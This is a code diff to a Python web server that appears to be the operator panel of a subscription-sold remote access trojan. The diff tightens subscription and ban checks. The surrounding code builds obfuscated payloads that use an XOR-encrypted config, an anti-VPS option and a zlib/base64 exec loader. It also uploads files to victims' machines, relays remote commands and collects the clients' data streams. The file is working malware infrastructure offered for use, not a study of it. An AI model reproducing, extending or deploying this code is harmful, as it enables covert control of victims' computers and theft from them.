@@ -85,6 +85,26 @@ def _validate_session_sync(token: str):
 
 async def validate_session(token: str): return await _to_thread(_validate_session_sync, token)
 
+# [FIX] — единая проверка статуса юзера: бан + подписка.
+# Возвращает (ok: bool, reason: str, role: str).
+def _user_status_sync(username: str):
+    docs = list(_w(db.collection("users"), "username", "==", username).limit(1).stream())
+    if not docs:
+        return False, "user_not_found", "guest"
+    u = docs[0].to_dict()
+    if u.get("banned"):
+        return False, "banned", u.get("role", "user")
+    role = u.get("role", "user")
+    if role == "admin":
+        return True, "admin", role
+    exp = _parse_iso(u.get("expires_at"))
+    if not exp or _now() > exp:
+        return False, "no_subscription", role
+    return True, "ok", role
+
+async def _user_status(username: str):
+    return await _to_thread(_user_status_sync, username)
+
 def read_html_file(filename):
     try:
         with open(os.path.join(os.path.dirname(os.path.abspath(__file__)), filename), "r", encoding="utf-8") as f: return f.read()
@@ -104,7 +124,6 @@ def _cookie_kwargs(request: Request):
     secure = request.url.scheme == "https" or request.headers.get("x-forwarded-proto") == "https"
     return dict(max_age=604800, httponly=True, samesite="lax", secure=secure)
 
-# [FIX 2] — единый хелпер проверки владения
 def _owns(username: str, client: dict) -> bool:
     if not username or not client: return False
     if client.get("owner") == username: return True
@@ -163,20 +182,28 @@ async def logout(request: Request):
 @app.get("/me")
 async def me(request: Request):
     session = await validate_session(request.cookies.get("session_token"))
-    if not session: return {"role": "guest"}
+    if not session: return {"role": "guest", "no_subscription": True}
+    ok, reason, role = await _user_status(session["username"])
     def _do():
         docs = list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream())
         if docs:
             u = docs[0].to_dict()
-            if u.get("banned"): return {"role": "guest"}
-            return {"role": u.get("role"), "username": session["username"], "expires_at": u.get("expires_at")}
-        return {"role": "guest"}
+            return {
+                "role": role,
+                "username": session["username"],
+                "expires_at": u.get("expires_at"),
+                "no_subscription": (not ok and reason == "no_subscription"),
+                "banned": u.get("banned", False),
+            }
+        return {"role": "guest", "no_subscription": True}
     return await _to_thread(_do)
 
 @app.get("/get_users")
 async def get_users(request: Request):
     session = await validate_session(request.cookies.get("session_token"))
-    if not session or session.get("role") != "admin": return JSONResponse({"error": "Access denied"}, status_code=403)
+    if not session: return JSONResponse({"error": "Not auth"}, status_code=401)
+    ok, reason, role = await _user_status(session["username"])
+    if not ok or role != "admin": return JSONResponse({"error": "Access denied", "reason": reason}, status_code=403)
     def _do():
         users = []
         for doc in db.collection("users").stream():
@@ -188,7 +215,9 @@ async def get_users(request: Request):
 @app.post("/admin_action")
 async def admin_action(request: Request, data: AdminActionData):
     session = await validate_session(request.cookies.get("session_token"))
-    if not session or session.get("role") != "admin": return JSONResponse({"error": "Access denied"}, status_code=403)
+    if not session: return JSONResponse({"error": "Not auth"}, status_code=401)
+    ok, reason, role = await _user_status(session["username"])
+    if not ok or role != "admin": return JSONResponse({"error": "Access denied", "reason": reason}, status_code=403)
     if data.username == ADMIN_LOGIN and data.action in ["ban", "remove_admin", "remove_days"]: return JSONResponse({"error": "Cannot modify main admin"}, status_code=400)
 
     def _do():
@@ -206,13 +235,15 @@ async def admin_action(request: Request, data: AdminActionData):
             exp = _parse_iso(ud.get("expires_at"))
             if exp: u.reference.update({"expires_at": (exp - timedelta(days=data.amount)).isoformat()})
         return True
-    ok = await _to_thread(_do)
-    return {"ok": True} if ok else {"error": "User not found"}
+    ok2 = await _to_thread(_do)
+    return {"ok": True} if ok2 else {"error": "User not found"}
 
 @app.post("/generate_key")
 async def gen_key(days: int, request: Request):
     session = await validate_session(request.cookies.get("session_token"))
-    if not session or session["role"] != "admin": return {"error": "access denied"}
+    if not session: return {"error": "not auth"}
+    ok, reason, role = await _user_status(session["username"])
+    if not ok or role != "admin": return {"error": "access denied"}
     import random, string
     key = f"KARA-{''.join(random.choices(string.ascii_uppercase + string.digits, k=6))}"
     await _to_thread(lambda: db.collection("keys").add({"key": key, "days": days, "used_by": None}))
@@ -221,7 +252,9 @@ async def gen_key(days: int, request: Request):
 @app.get("/get_keys")
 async def get_keys(request: Request):
     session = await validate_session(request.cookies.get("session_token"))
-    if not session or session["role"] != "admin": return {"keys": []}
+    if not session: return {"keys": []}
+    ok, reason, role = await _user_status(session["username"])
+    if not ok or role != "admin": return {"keys": []}
     def _do(): return [{"key": d.to_dict().get("key"), "days": d.to_dict().get("days")} for d in db.collection("keys").stream() if d.to_dict().get("used_by") is None]
     return {"keys": await _to_thread(_do)}
 
@@ -229,6 +262,8 @@ async def get_keys(request: Request):
 async def share_client(request: Request, data: ShareData):
     session = await validate_session(request.cookies.get("session_token"))
     if not session: return JSONResponse({"error": "Not auth"}, status_code=401)
+    ok, reason, role = await _user_status(session["username"])
+    if not ok: return JSONResponse({"error": "No access", "reason": reason}, status_code=403)
     
     def _do():
         license_id = data.client_id.split('__')[0]
@@ -245,9 +280,8 @@ async def share_client(request: Request, data: ShareData):
         doc.reference.update({"shared_with": shared})
         return True, "Success"
         
-    ok, msg = await _to_thread(_do)
-    if ok:
-        # [FIX 3] — обновляем shared_with у подключённого клиента в памяти + рассылаем
+    ok2, msg = await _to_thread(_do)
+    if ok2:
         for cid, c in clients.items():
             if cid.lower().split('__')[0] == data.client_id.split('__')[0]:
                 shared = c.get("shared_with") or []
@@ -262,15 +296,13 @@ async def share_client(request: Request, data: ShareData):
 async def upload_chunk(request: Request, client_id: str = Form(...), file_id: str = Form(...), chunk_index: int = Form(...), total_chunks: int = Form(...), filename: str = Form(...), path: str = Form("%TEMP%"), chunk: UploadFile = File(...)):
     session = await validate_session(request.cookies.get("session_token"))
     if not session: return JSONResponse({"error": "Not auth"}, status_code=401)
+    ok, reason, role = await _user_status(session["username"])
+    if not ok: return JSONResponse({"error": "No access", "reason": reason}, status_code=403)
     c = clients.get(client_id)
-    if not c:
-        return JSONResponse({"error": "client offline"}, status_code=404)
-    # [FIX 5] — проверка владения
-    if not _owns(session["username"], c):
-        return JSONResponse({"error": "access denied"}, status_code=403)
+    if not c: return JSONResponse({"error": "client offline"}, status_code=404)
+    if not _owns(session["username"], c): return JSONResponse({"error": "access denied"}, status_code=403)
     chunk_data = await chunk.read()
-    if len(chunk_data) > 5 * 1024 * 1024:
-        return {"error": "chunk too large (max 5MB)"}
+    if len(chunk_data) > 5 * 1024 * 1024: return {"error": "chunk too large (max 5MB)"}
     header = {"file": {"file_id": file_id, "filename": filename, "chunk_index": chunk_index, "total_chunks": total_chunks, "path": path, "size": len(chunk_data)}}
     try:
         if c["ws"].client_state != WebSocketState.CONNECTED: return {"error": "client ws disconnected"}
@@ -283,52 +315,36 @@ async def upload_chunk(request: Request, client_id: str = Form(...), file_id: st
 async def build_exe(request: Request, name: str = Form("client"), mutex: str = Form("KARAR_DEFAULT"), comment: str = Form(""), stub: str = Form("python"), antivps: bool = Form(False), build_type: str = Form("py")):
     session = await validate_session(request.cookies.get("session_token"))
     if not session: return JSONResponse({"error": "Not auth"}, status_code=403)
-
-    docs = await _to_thread(lambda: list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream()))
-    if not docs: return JSONResponse({"error": "User not found"}, status_code=404)
-    u = docs[0].to_dict()
-    if u.get("role") != "admin":
-        exp = _parse_iso(u.get("expires_at"))
-        if not exp or _now() > exp:
-            return JSONResponse({"error": "Подписка истекла или отсутствует"}, status_code=403)
-
+    ok, reason, role = await _user_status(session["username"])
+    if not ok: return JSONResponse({"error": "No subscription", "reason": reason}, status_code=403)
     owner = session["username"]
     safe_name = "".join(c for c in name if c.isalnum() or c in "._-") or "client"
-
     base_url = os.environ.get("PUBLIC_BASE", "").strip().rstrip("/")
     if not base_url: return JSONResponse({"error": "PUBLIC_BASE not configured"}, status_code=500)
     if base_url.startswith("https://"): base_url = "wss://" + base_url[len("https://"):]
     elif base_url.startswith("http://"): base_url = "ws://" + base_url[len("http://"):]
     if not base_url.endswith("/ws/client"): base_url = f"{base_url}/ws/client"
-
     dir_path = os.path.dirname(os.path.abspath(__file__))
     try:
         with open(os.path.join(dir_path, "client2.py"), "r", encoding="utf-8") as f: payload_code = f.read()
     except FileNotFoundError: return JSONResponse({"error": "client2.py not found"}, status_code=500)
-
     token = secrets.token_urlsafe(24)
     license_id = f"{safe_name.lower()}_{secrets.token_hex(4)}"
-
     config = {"owner": owner, "server": base_url, "token": token, "license_id": license_id, "mutex": mutex, "antivps": antivps}
     key = "Nikt0Key"
     encrypted = "".join(chr(ord(ch) ^ ord(key[i % len(key)])) for i, ch in enumerate(json.dumps(config)))
     enc_b64 = base64.b64encode(encrypted.encode()).decode()
-
     final_payload = payload_code.replace('CFG_B64 = "CFG_B64"', f'CFG_B64 = "{enc_b64}"').replace('CFG_KEY = "CFG_KEY"', f'CFG_KEY = "{key}"')
-
     def _reg():
         db.collection("client_tokens").document(license_id).set({"token": token, "owner": owner, "name": license_id, "shared_with": []})
     await _to_thread(_reg)
-    
     print(f"[BUILD] Created license {license_id} for owner {owner}", flush=True)
-
     if build_type == "py" or stub == "python":
         compressed = zlib.compress(final_payload.encode())
         xor_key = secrets.token_bytes(16)
         key_b64 = base64.b64encode(xor_key).decode()
         xor_data = bytes([b ^ xor_key[i % len(xor_key)] for i, b in enumerate(compressed)])
         enc_payload = base64.b64encode(xor_data).decode()
-
         loader = f"""import zlib, base64
 key = base64.b64decode("{key_b64}")
 data = base64.b64decode("{enc_payload}")
@@ -336,8 +352,19 @@ raw = bytes([b ^ key[i % len(key)] for i, b in enumerate(data)])
 exec(zlib.decompress(raw).decode())
 """
         return Response(content=loader, media_type="text/plain", headers={"Content-Disposition": f"attachment; filename={safe_name}.py"})
-
     return JSONResponse({"error": "Unknown build type"}, status_code=400)
+
+# [DEBUG] — отладка: кто чей клиент. Удали после проверки.
+@app.get("/debug_clients")
+async def debug_clients(request: Request):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session: return JSONResponse({"error": "Not auth"}, status_code=401)
+    ok, reason, role = await _user_status(session["username"])
+    if not ok or role != "admin": return JSONResponse({"error": "Access denied"}, status_code=403)
+    out = []
+    for cid, c in clients.items():
+        out.append({"client_id": cid, "owner": c.get("owner"), "name": c.get("name"), "shared_with": c.get("shared_with", [])})
+    return {"count": len(out), "clients": out, "me": session["username"]}
 
 _notify_lock = asyncio.Lock()
 _notify_pending = False
@@ -351,13 +378,16 @@ async def _notify_worker():
             _notify_pending = False
         await _do_notify()
 
-# [FIX 1] — главный фикс: фильтрация по owner + shared_with
 async def _do_notify():
     if not admin_connections: return
     snapshot = list(clients.items())
     for ws, sess in list(admin_connections.items()):
         try:
             username = sess.get("username")
+            # [FIX] — если у админа нет подписки (и он не админ) — не шлём ему вообще ничего
+            ok, reason, role = await _user_status(username)
+            if not ok:
+                continue
             clist = []
             for cid, c in snapshot:
                 if not _owns(username, c):
@@ -368,6 +398,8 @@ async def _do_notify():
                     "owner": c.get("owner", "Unknown"),
                     "status": "online"
                 })
+            # [DEBUG] лог — смотри, кому сколько ушло
+            print(f"[NOTIFY] -> {username} (role={role}) count={len(clist)}", flush=True)
             await ws.send_text(json.dumps({"type": "clients", "clients": clist}))
         except Exception:
             pass
@@ -394,14 +426,10 @@ async def _admin_bin_sender(ws):
     try:
         while True:
             data = await q.get()
-            if ws.client_state != WebSocketState.CONNECTED:
-                break
-            try:
-                await ws.send_bytes(data)
-            except Exception:
-                break
-    except asyncio.CancelledError:
-        pass
+            if ws.client_state != WebSocketState.CONNECTED: break
+            try: await ws.send_bytes(data)
+            except Exception: break
+    except asyncio.CancelledError: pass
     finally:
         _admin_bin_queues.pop(ws, None)
         _admin_bin_tasks.pop(ws, None)
@@ -425,26 +453,22 @@ async def websocket_admin(websocket: WebSocket):
     await websocket.accept()
     session = await validate_session(websocket.cookies.get("session_token"))
     if not session: await websocket.close(code=4401); return
-
-    def _check_ban():
-        docs = list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream())
-        if docs and docs[0].to_dict().get("banned"): return True
-        return False
-    if await _to_thread(_check_ban): await websocket.close(code=4403); return
+    ok, reason, role = await _user_status(session["username"])
+    if not ok:
+        print(f"[WS ADMIN] {session['username']} rejected: {reason}", flush=True)
+        await websocket.close(code=4403); return
 
     username = session["username"]; active_users.add(username)
     admin_connections[websocket] = session
     _ensure_admin_queue(websocket)
-    print(f"[WS ADMIN] {username} connected", flush=True)
+    print(f"[WS ADMIN] {username} connected (role={role})", flush=True)
     try:
         await notify_clients()
         while True:
             data = await websocket.receive()
             if data.get("type") == "websocket.disconnect": break
-            
             if "bytes" in data and data["bytes"]:
                 bin_data = data["bytes"]
-                # [FIX 4] — бинарь от админа только его клиентам (owner + shared)
                 for cid, c in clients.items():
                     if _owns(username, c):
                         try:
@@ -452,12 +476,9 @@ async def websocket_admin(websocket: WebSocket):
                                 await c["ws"].send_bytes(bin_data)
                         except: pass
                 continue
-
             if not data.get("text"): continue
             try: msg = json.loads(data["text"])
             except: continue
-            
-            # [FIX 4] — все команды через _owns
             if msg.get("action") == "command":
                 cid, cmd = msg.get("client_id"), msg.get("cmd")
                 target = clients.get(cid)
@@ -496,7 +517,6 @@ async def websocket_admin(websocket: WebSocket):
         _cleanup_admin(websocket)
         print(f"[WS ADMIN] {username} disconnected", flush=True)
 
-# [FIX 2] — websocket_client: owner + shared_with читаются из БД, token обязателен
 @app.websocket("/ws/client/{client_id}")
 async def websocket_client(websocket: WebSocket, client_id: str, token: str = "", owner: str = ""):
     await websocket.accept()
@@ -513,6 +533,9 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
             if not token or info.get("token") != token:
                 print(f"[WS CLIENT] Token mismatch for {license_id}", flush=True)
                 return None
+            if not info.get("owner"):
+                print(f"[WS CLIENT] License {license_id} has no owner — rebuild required", flush=True)
+                return None
             return {
                 "owner": info.get("owner"),
                 "name": info.get("name", license_id),
@@ -523,21 +546,14 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
             return None
 
     info = await _to_thread(_check_owner_license)
-    if not info or not info.get("owner"):
+    if not info:
         try: await websocket.close(code=4401)
         except: pass
         return
 
     real_owner = info["owner"]
     shared_with = list(info["shared_with"])
-
-    clients[key] = {
-        "ws": websocket,
-        "owner": real_owner,
-        "name": info["name"],
-        "shared_with": shared_with,
-    }
-
+    clients[key] = {"ws": websocket, "owner": real_owner, "name": info["name"], "shared_with": shared_with}
     print(f"[WS CLIENT] {key} connected owner={real_owner}", flush=True)
     await notify_clients()
 
@@ -545,7 +561,6 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
         while True:
             data = await websocket.receive()
             if data.get("type") == "websocket.disconnect": break
-
             if "bytes" in data and data["bytes"]:
                 bin_data = data["bytes"]
                 for ws, sess in list(admin_connections.items()):
@@ -553,14 +568,9 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
                     if _owns(uname, {"owner": real_owner, "shared_with": shared_with}):
                         _push_admin_bin(ws, bin_data)
                 continue
-
-            if "text" not in data or not data["text"]:
-                continue
-            try:
-                msg = json.loads(data["text"])
-            except:
-                continue
-
+            if "text" not in data or not data["text"]: continue
+            try: msg = json.loads(data["text"])
+            except: continue
             if msg.get("type") == "log":
                 payload = json.dumps({"type": "log", "client_id": key, "text": msg.get("text", "")})
                 await _broadcast_admin(payload, real_owner, shared_with)
